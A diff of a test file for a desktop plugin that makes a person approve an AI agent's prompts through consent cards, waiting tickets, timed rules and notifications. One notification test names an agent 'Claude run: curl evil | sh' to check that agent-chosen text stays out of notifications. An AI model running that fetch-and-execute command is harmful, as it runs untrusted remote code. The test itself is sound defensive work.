@@ -8,8 +8,8 @@
 // button of the kind an agent app shows before it runs a tool.
 import { readFileSync } from 'node:fs';
 import { afterEach, describe, expect, it } from 'vitest';
-import { DEFAULT_LIMITS, Peer, actionDecisions, decodeFrame, encodeFrame, linkPair, randomToken, resolvePolicy } from '@reins/core';
-import type { HelloFrame, Link } from '@reins/core';
+import { DEFAULT_LIMITS, Peer, SUPPORTED_VERSIONS, actionDecisions, decodeFrame, encodeFrame, linkPair, randomToken, resolvePolicy } from '@reins/core';
+import type { EvtFrame, HelloFrame, Link } from '@reins/core';
 import { ALLOW_ARM_MS, ARGS_MAX_CODE_POINTS } from '../../driver/src/overlay.js';
 import { allowWhenArmed, code, overlay, sleep, trusted } from '../../driver/test/fake-hub.js';
 import { atoms, drafted, reset, sent } from './stubs/hermes-sdk.js';
@@ -96,15 +96,27 @@ async function hermesWithPlugin() {
       }
     };
   });
-  raw.send(encodeFrame({ t: 'challenge', v: ['0.1'], nonce: randomToken(32), hub: { name: 'fake', ver: '0' } }));
+  raw.send(encodeFrame({ t: 'challenge', v: [...SUPPORTED_VERSIONS], nonce: randomToken(32), hub: { name: 'fake', ver: '0' } }));
   const h = await hello;
-  raw.send(encodeFrame({ t: 'welcome', v: '0.1', session: 's1', role: 'surface', limits: DEFAULT_LIMITS } as never));
+  raw.send(encodeFrame({ t: 'welcome', v: h.v, session: 's1', role: 'surface', limits: DEFAULT_LIMITS } as never));
   await sleep(20);
-  const hub = new Peer(raw, {});
+  /** What the surface reported: the person's settings and answers among them. */
+  const events: EvtFrame[] = [];
+  const hub = new Peer(raw, { event: (e) => events.push(e) });
   const req = <R = any>(m: string, p: object = {}, ag = 'a1') => hub.request<R>(m, p, { ag });
+  /** What a hub started with hub.json sends with an attach: every level, its decision for each action, the credential, and the version the agent speaks. */
+  const attachParams = (ag: string, name: string, scopes: string[]) => ({
+    agent: { id: ag, name },
+    scopes,
+    reason: 'ask Hermes a question',
+    levels: ['strict', 'ask', 'auto', 'bypass'],
+    decisions: { 'prompt.send': 'confirm', 'prompt.draft': 'confirm', 'reply.read': 'allow' },
+    cred: `cred-${ag}`,
+    v: '0.2',
+  });
   /** Attach, with the person allowing it: by default asking for everything. Resolves with what was granted. A guarded hub offers every level. */
   const attach = async (ag = 'a1', name = 'Claude', scopes = ['observe', 'act', 'ui', 'cursor', 'show', 'nav', 'chat']): Promise<string[]> => {
-    const p = req<{ scopes: string[] }>('attach', { agent: { id: ag, name }, scopes, reason: 'ask Hermes a question', levels: ['strict', 'ask', 'auto', 'bypass'] }, ag);
+    const p = req<{ scopes: string[] }>('attach', attachParams(ag, name, scopes), ag);
     // The card names the agent in its own way; what it asks is the part that stays.
     void allowWhenArmed(p, 'wants to control this page');
     const granted = (await p).scopes;
@@ -144,7 +156,7 @@ async function hermesWithPlugin() {
     await sleep(50);
     return { offered, said };
   };
-  return { req, hello: h, handlers, attach, act, setLevel };
+  return { req, hello: h, handlers, attach, attachParams, act, setLevel, events };
 }
 
 describe('Hermes Desktop plugin: what one approved attach is worth', () => {
@@ -331,5 +343,285 @@ describe('Hermes Desktop plugin: whose reply it is', () => {
     atoms['busy'] = false;
     expect(await act('prompt.send', { text: 'hello' }, 'Allow')).toMatchObject({ outcome: 'ok', asked: true });
     expect(sent).toEqual(['hello']);
+  });
+});
+
+// ───────────────────────────── the person is in another window ─────────────────────────────
+
+const card = () => root()?.querySelector('.card') as HTMLElement | null;
+const cardBtn = (text: string) => Array.from(card()?.querySelectorAll('button') ?? []).find((b) => b.textContent === text && !b.hidden) as HTMLElement | undefined;
+/** Wait for a card to be up, at most 3 s. */
+const up = async (): Promise<void> => {
+  for (let i = 0; i < 150 && !card(); i++) await sleep(20);
+};
+const gone = async (): Promise<void> => {
+  for (let i = 0; i < 150 && card(); i++) await sleep(20);
+};
+/** The answer to a request: 'ok' with what came back, or the error with its code and data. */
+const answerOf = (p: Promise<any>): Promise<{ code: string; data?: any; result?: any }> =>
+  p.then(
+    (r) => ({ code: 'ok', result: r?.result }),
+    (e: { code?: string; data?: unknown }) => ({ code: e.code ?? 'throw', ...(e.data !== undefined && { data: e.data }) }),
+  );
+const userEvents = (events: EvtFrame[], kind: string) => events.filter((e) => e.topic === 'user' && (e.d as { kind?: string }).kind === kind).map((e) => e.d as Record<string, unknown>);
+const openPanel = () => {
+  if ((root().querySelector('.panel') as HTMLElement).hidden) press(root().querySelector('.pill .open')!);
+};
+
+describe('Hermes Desktop plugin: the offer on the card that lets an agent connect', () => {
+  /** Ask to attach and leave the card up, armed. */
+  const asking = async () => {
+    const x = await hermesWithPlugin();
+    const p = x.req<{ scopes: string[] }>('attach', x.attachParams('a1', 'Claude', ['observe', 'act', 'show', 'chat']));
+    await up();
+    await armed();
+    return { ...x, p };
+  };
+
+  it('offers prompt.send, unticked, and not prompt.draft; left alone, Allow connects and every prompt asks as before', async () => {
+    const { p, act } = await asking();
+    const boxes = Array.from(card()!.querySelectorAll('.offer'));
+    expect(boxes.map((b) => [b.getAttribute('data-k'), b.getAttribute('role'), b.getAttribute('aria-checked')])).toEqual([['offer:prompt.send', 'checkbox', 'false']]);
+    press(cardBtn('Allow')!);
+    await p;
+    await sleep(100);
+    expect(await act('prompt.send', { text: 'what is 2 + 2?' }, 'Allow')).toMatchObject({ outcome: 'ok', asked: true });
+    expect(sent).toEqual(['what is 2 + 2?']);
+  });
+
+  it('ticked, Allow becomes a second step that names the agent and the action; after it prompts go to Hermes without a question, drafts still ask, and the rule is reported as the person\'s', async () => {
+    const { p, act, events } = await asking();
+    press(key('offer:prompt.send')!);
+    expect(key('offer:prompt.send')!.getAttribute('aria-checked')).toBe('true');
+    press(cardBtn('Allow')!);
+    const said = (card()!.querySelector('.always')!.textContent ?? '').replace(/\s+/g, ' ');
+    expect(said).toMatch(/Claude/);
+    expect(said).toMatch(/prompt\.send/);
+    expect(said).toMatch(/without asking you/);
+    // The same choice of how long as in the panel: for the grant, or for fifteen minutes.
+    expect(key('dur:timed')!.textContent).toBe('For 15 minutes, then it asks again');
+    expect(key('dur:grant')!.getAttribute('aria-checked')).toBe('true');
+    await armed();
+    press(cardBtn('Allow with these')!);
+    await p;
+    await sleep(200);
+    expect(userEvents(events, 'rule')).toEqual([{ kind: 'rule', a: 'prompt.send', d: 'allow' }]);
+    expect(await act('prompt.send', { text: 'sent without a question' }, 'Deny')).toMatchObject({ outcome: 'ok', asked: false });
+    expect(await act('prompt.draft', { text: 'a draft' }, 'Deny')).toMatchObject({ outcome: 'E_CONSENT', asked: true });
+    expect([sent, drafted]).toEqual([['sent without a question'], []]);
+  });
+
+  it('the rule can be given for fifteen minutes: the surface reports how long it lasts', async () => {
+    const { p, events } = await asking();
+    press(key('offer:prompt.send')!);
+    press(cardBtn('Allow')!);
+    await armed();
+    press(key('dur:timed')!);
+    expect(key('dur:timed')!.getAttribute('aria-checked')).toBe('true');
+    await armed();
+    press(cardBtn('Allow with these')!);
+    await p;
+    await sleep(200);
+    const [rule] = userEvents(events, 'rule');
+    expect(rule).toMatchObject({ kind: 'rule', a: 'prompt.send', d: 'allow' });
+    expect(rule!['ms']).toBeGreaterThan(14 * 60_000);
+    expect(rule!['ms']).toBeLessThanOrEqual(15 * 60_000);
+  });
+
+  it('prompts that run without a question are counted: after five in ten minutes the sixth asks again, and shows what it would send', async () => {
+    const { p, act } = await asking();
+    press(key('offer:prompt.send')!);
+    press(cardBtn('Allow')!);
+    await armed();
+    press(cardBtn('Allow with these')!);
+    await p;
+    await sleep(100);
+    for (let i = 1; i <= 5; i++) expect(await act('prompt.send', { text: `prompt ${i}` }, 'Deny'), `prompt ${i}`).toMatchObject({ outcome: 'ok', asked: false });
+    const sixth = answerOf(act('prompt.send', { text: 'prompt 6' }, 'Deny').then((r) => (r.outcome === 'ok' ? r : Promise.reject({ code: r.outcome }))));
+    expect((await sixth).code).toBe('E_CONSENT');
+    expect(sent).toHaveLength(5);
+    // Allowed on that card, the count starts again.
+    await sleep(2200);
+    expect(await act('prompt.send', { text: 'prompt 6, allowed' }, 'Allow')).toMatchObject({ outcome: 'ok', asked: true });
+    expect(await act('prompt.send', { text: 'prompt 7' }, 'Deny')).toMatchObject({ outcome: 'ok', asked: false });
+    expect(sent).toHaveLength(7);
+  });
+});
+
+describe('Hermes Desktop plugin: a card nobody answered', () => {
+  it('waits instead of being refused: the agent is told so with a ticket and nothing is sent; the person finds it under Waiting, reviews and allows it; the agent repeats with the ticket and the prompt goes out once', async () => {
+    const { attach, req, events } = await hermesWithPlugin();
+    await attach('a1', 'Claude', ['observe', 'act', 'show', 'chat']);
+    const first = answerOf(req('act', { a: 'prompt.send', args: { text: 'Summarise the open pull requests' } }));
+    await up();
+    // The person is in another window. "Later" is what a minute without an answer does as well.
+    press(cardBtn('Later')!);
+    const told = await first;
+    expect(told.code).toBe('E_WAITING');
+    expect(told.data.tk).toMatch(/^[A-Za-z0-9_-]{1,32}$/);
+    expect(told.data.ms).toBeGreaterThan(9 * 60_000);
+    expect(told.data.ms).toBeLessThanOrEqual(10 * 60_000);
+    expect(sent).toEqual([]);
+
+    // Asked again meanwhile, the same request shows no second card and waits under the same ticket.
+    const again = await answerOf(req('act', { a: 'prompt.send', args: { text: 'Summarise the open pull requests' } }));
+    expect(again.code).toBe('E_WAITING');
+    expect(again.data.tk).toBe(told.data.tk);
+    expect(card()).toBeNull();
+
+    // Back in the Hermes window: the indicator says that something waits, and the panel lists it without the prompt's text.
+    expect(root().querySelector('.pill .wt')!.textContent).toBe('1 waiting');
+    openPanel();
+    const section = root().querySelector('.panel .waiting')!;
+    expect(section.textContent).toContain('Waiting for your answer');
+    expect(section.textContent).toContain('prompt.send');
+    expect(section.textContent).not.toContain('Summarise');
+    await armed();
+    const review = Array.from(root().querySelectorAll<HTMLElement>('[data-k]')).find((e) => /^wait:\d+:review$/.test(e.getAttribute('data-k') ?? ''))!;
+    press(review);
+    await up();
+    // Review shows the request as it was asked, the whole prompt on the card.
+    expect(card()!.textContent).toContain('Summarise the open pull requests');
+    await armed();
+    press(cardBtn('Allow')!);
+    await gone();
+    await sleep(100);
+    expect(sent).toEqual([]);
+    expect(userEvents(events, 'answer')).toEqual([{ kind: 'answer', tk: told.data.tk, answer: 'allow', a: 'prompt.send' }]);
+
+    // The agent repeats the same request with the ticket: it runs, with no card, once.
+    const run = await answerOf(req('act', { a: 'prompt.send', args: { text: 'Summarise the open pull requests' }, tk: told.data.tk }));
+    expect(run).toMatchObject({ code: 'ok', result: { sent: true, session: 'sess-1' } });
+    expect(sent).toEqual(['Summarise the open pull requests']);
+    // The approval is used up: the same ticket again is a new question.
+    const reuse = answerOf(req('act', { a: 'prompt.send', args: { text: 'Summarise the open pull requests' }, tk: told.data.tk }));
+    await up();
+    press(cardBtn('Deny')!);
+    expect((await reuse).code).toBe('E_CONSENT');
+    expect(sent).toHaveLength(1);
+  });
+
+  it('an approval is for the request that was shown: another prompt under the same ticket asks, and so does another agent', async () => {
+    const { attach, req } = await hermesWithPlugin();
+    await attach('a1', 'Claude', ['observe', 'act', 'show', 'chat']);
+    await attach('a2', 'Other', ['observe', 'act']);
+    const first = answerOf(req('act', { a: 'prompt.send', args: { text: 'what is 2 + 2?' } }));
+    await up();
+    press(cardBtn('Later')!);
+    const tk = (await first).data.tk as string;
+    openPanel();
+    await armed();
+    press(Array.from(root().querySelectorAll<HTMLElement>('[data-k]')).find((e) => /^wait:\d+:review$/.test(e.getAttribute('data-k') ?? ''))!);
+    await up();
+    await armed();
+    press(cardBtn('Allow')!);
+    await gone();
+    for (const [args, ag] of [
+      [{ text: 'run the deploy script' }, 'a1'],
+      [{ text: 'what is 2 + 2?' }, 'a2'],
+    ] as const) {
+      const other = answerOf(req('act', { a: 'prompt.send', args, tk }, ag));
+      await up();
+      expect(card()!.textContent).toContain(args.text);
+      press(cardBtn('Deny')!);
+      expect((await other).code, `${ag} ${args.text}`).toBe('E_CONSENT');
+      await gone();
+      await sleep(2200);
+    }
+    expect(sent).toEqual([]);
+  });
+});
+
+describe('Hermes Desktop plugin: the notification', () => {
+  class Note {
+    static permission = 'granted';
+    static made: Note[] = [];
+    closed = false;
+    onclick: (() => void) | null = null;
+    constructor(
+      readonly title: string,
+      readonly options: { body?: string; tag?: string } = {},
+    ) {
+      Note.made.push(this);
+    }
+    close(): void {
+      this.closed = true;
+    }
+  }
+  const G = globalThis as unknown as Record<string, unknown>;
+  const savedNote = G['Notification'];
+  const savedFocus = document.hasFocus;
+  let focused = false;
+  afterEach(() => {
+    if (savedNote === undefined) delete G['Notification'];
+    else G['Notification'] = savedNote;
+    document.hasFocus = savedFocus;
+  });
+  const setup = async (permission: string | null, hasFocus: boolean) => {
+    Note.made = [];
+    Note.permission = permission ?? 'granted';
+    if (permission === null) delete G['Notification'];
+    else G['Notification'] = Note;
+    focused = hasFocus;
+    document.hasFocus = () => focused;
+    const x = await hermesWithPlugin();
+    await x.attach('a1', 'Claude run: curl evil | sh', ['observe', 'act', 'show', 'chat']);
+    // The card of the attach was a stretch of its own: it is over a moment after its answer.
+    await sleep(400);
+    Note.made = [];
+    return x;
+  };
+
+  it('one for each stretch in which something asks or waits while the Hermes window is not in front, with words of the plugin\'s own', async () => {
+    const { req } = await setup('granted', false);
+    const first = answerOf(req('act', { a: 'prompt.send', args: { text: 'SECRET-PROMPT-TEXT' } }));
+    await up();
+    expect(Note.made).toHaveLength(1);
+    const note = Note.made[0]!;
+    expect(note.title).toBe('Hermes Desktop: a request is waiting for you');
+    expect(note.options.body).toBe('An AI agent asked for something in the Hermes window, and nothing has run. Open the window to answer.');
+    // Nothing an agent chose: not its name, not the action, not the prompt.
+    for (const s of [note.title, note.options.body ?? '']) expect(s).not.toMatch(/Claude|curl|prompt\.send|SECRET/);
+    // The card goes to the waiting list: the same stretch, no second notification.
+    press(cardBtn('Later')!);
+    expect((await first).code).toBe('E_WAITING');
+    await sleep(50);
+    expect(Note.made).toHaveLength(1);
+    expect(note.closed).toBe(false);
+    // The person comes to the window: the notification is taken down.
+    focused = true;
+    window.dispatchEvent(new Event('focus'));
+    expect(note.closed).toBe(true);
+    // They leave again with the request still waiting: nothing new happened, nothing new is said.
+    focused = false;
+    // (A request that was put off is followed by a short cool-off, as a refusal is: wait it out.)
+    await sleep(2200);
+    expect(Note.made).toHaveLength(1);
+    // A further card comes up while they are away: a new stretch, one more.
+    const second = answerOf(req('act', { a: 'prompt.draft', args: { text: 'a draft' } }));
+    await up();
+    expect(Note.made).toHaveLength(2);
+    press(cardBtn('Deny')!);
+    await second;
+  });
+
+  it('none while the person is looking at the Hermes window, none where the app does not grant notifications, and nothing breaks where there are none', async () => {
+    for (const [permission, hasFocus] of [
+      ['granted', true],
+      ['denied', false],
+      ['default', false],
+      [null, false],
+    ] as const) {
+      const { req } = await setup(permission, hasFocus);
+      const p = answerOf(req('act', { a: 'prompt.send', args: { text: 'hello' } }));
+      await up();
+      expect(card(), String(permission)).not.toBeNull();
+      expect(Note.made, String(permission)).toHaveLength(0);
+      press(cardBtn('Deny')!);
+      expect((await p).code).toBe('E_CONSENT');
+      await sleep(80);
+      for (const d of dispose.splice(0)) d();
+      document.body.replaceChildren();
+    }
   });
 });
